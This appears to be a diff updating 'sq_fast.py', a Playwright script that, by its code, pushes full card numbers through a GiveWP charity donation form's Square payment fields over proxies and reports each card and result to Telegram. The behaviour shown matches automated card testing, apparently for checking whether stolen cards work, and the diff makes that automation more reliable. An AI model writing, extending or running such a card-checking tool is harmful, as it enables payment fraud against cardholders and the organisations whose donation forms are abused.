@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  sq_fast.py — v7.0 — exact original card timing + debug
+#  sq_fast.py — v7.1 — wait_donate_button + dump buttons
 # ============================================================
 
 import re, time, json, sys, asyncio, os
@@ -187,6 +187,27 @@ async def _click_with_wait(frame, selectors, timeout_s=8.0, poll_s=0.25):
     return False
 
 
+async def wait_donate_button(frame, timeout_s=15.0):
+    deadline = time.time() + timeout_s
+    while time.time() < deadline:
+        for sel in ['button[type="submit"]:has-text("Donate now")',
+                    'button:has-text("Donate now")',
+                    'button[type="submit"]']:
+            try:
+                loc = frame.locator(sel).first
+                if await loc.count() > 0:
+                    try:
+                        txt = (await loc.inner_text()).strip().lower()
+                    except Exception:
+                        txt = ""
+                    if 'donate' in txt or 'submit' in txt or not txt:
+                        return loc
+            except Exception:
+                continue
+        await asyncio.sleep(0.25)
+    return None
+
+
 STEP2_COND = """() => {
     const steps = document.querySelectorAll('.givewp-donation-form__step');
     for (const s of steps) {
@@ -237,7 +258,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             await tg(line)
 
     if tg_updates:
-        await tg(f"🚀 square check v7.0\ncard: {card_full}\nproxy: {proxy_dict['server'] if proxy_dict else 'direct'}")
+        await tg(f"🚀 square check v7.1\ncard: {card_full}\nproxy: {proxy_dict['server'] if proxy_dict else 'direct'}")
 
     async with async_playwright() as pw:
         browser = await pw.chromium.launch(
@@ -270,7 +291,6 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             response_data = {"checkout_response": None}
             console_logs = []
 
-            # capture console logs for debug
             def on_console(msg):
                 try:
                     if msg.type in ("error", "warning"):
@@ -339,8 +359,9 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 await screenshot(page, "iframe_fail")
                 raise ProxyFail("iframe not found after reload")
 
-            # one_time
+            # one_time — make sure it's selected
             t0 = time.time()
+            one_time_selected = False
             for sel in ['button:has-text("One Time")', 'label:has-text("One Time")',
                         'div[role="radio"]:has-text("One Time")', 'span:has-text("One Time")',
                         'li:has-text("One Time")', '[data-value="one-time"]',
@@ -348,9 +369,23 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 try:
                     loc = give_frame.locator(sel).first
                     if await loc.count() > 0:
+                        try:
+                            cls = (await loc.get_attribute("class")) or ""
+                            aria = (await loc.get_attribute("aria-checked")) or ""
+                            if "active" in cls.lower() or aria == "true":
+                                one_time_selected = True
+                                log("✓ one_time already selected")
+                                break
+                        except Exception:
+                            pass
                         await loc.click(timeout=2000, force=True)
+                        await give_frame.wait_for_timeout(300)
+                        one_time_selected = True
+                        log("✓ one_time clicked")
                         break
                 except Exception: continue
+            if not one_time_selected:
+                log("⚠ one_time not selected")
             await _t("one_time", t0)
 
             # amount
@@ -360,15 +395,27 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                     break
             await _t("amount", t0)
 
-            # donate
+            # donate — wait_donate_button + click
             t0 = time.time()
-            donate_clicked = await _click_with_wait(
-                give_frame,
-                ['button[type="submit"]:has-text("Donate now")',
-                 'button:has-text("Donate now")',
-                 'button[type="submit"]'],
-                timeout_s=8.0,
-            )
+            donate_btn = await wait_donate_button(give_frame, 15.0)
+            donate_clicked = False
+            if donate_btn:
+                try:
+                    await donate_btn.scroll_into_view_if_needed()
+                    await donate_btn.click(timeout=5000, force=True)
+                    donate_clicked = True
+                    log("✓ donate clicked")
+                except Exception as e:
+                    log(f"donate click err: {str(e)[:80]}")
+            else:
+                try:
+                    btns = await give_frame.evaluate(
+                        "() => Array.from(document.querySelectorAll('button')).map(b => b.innerText.trim())"
+                    )
+                    log(f"buttons in frame: {btns}")
+                    await tg(f"⚠ donate button not found\nbuttons: {str(btns)[:800]}")
+                except Exception:
+                    pass
             await _t("donate_click", t0, extra=f"(ok={donate_clicked})")
             if not donate_clicked:
                 await screenshot(page, "donate_fail")
@@ -460,7 +507,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                              ('input[name="zip"]', zip_code)]:
                 await _fill_fast(give_frame, sel, val)
 
-            # state — select_option
+            # state
             state_selected = False
             for sel in ['select[name="state"]', 'select[autocomplete="address-level1"]']:
                 try:
@@ -475,7 +522,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             if not state_selected:
                 log("⚠ state could not be selected")
 
-            # square radio — click label/div
+            # square radio
             clicked_square = False
             for sel in ['input#square', 'label[for="square"]',
                         'label:has-text("Credit Card")',
@@ -536,7 +583,6 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             ok3 = await type_card(['#cvv', 'input[name="cvv"]'], cv)
             log(f"card fill: number={ok1} exp={ok2} cvv={ok3}")
 
-            # postal code
             await card_frame.wait_for_timeout(1000)
             ok4 = await type_card(['#postalCode', 'input[name="postalCode"]', 'input[name="postal_code"]',
                                    'input[autocomplete="postal-code"]', 'input[placeholder*="postal" i]',
@@ -571,7 +617,6 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
 
             if not nonce_ok:
                 await screenshot(page, "nonce_fail")
-                # also debug: dump all inputs in give_frame
                 try:
                     all_inputs = await give_frame.evaluate("""() => {
                         const out = [];
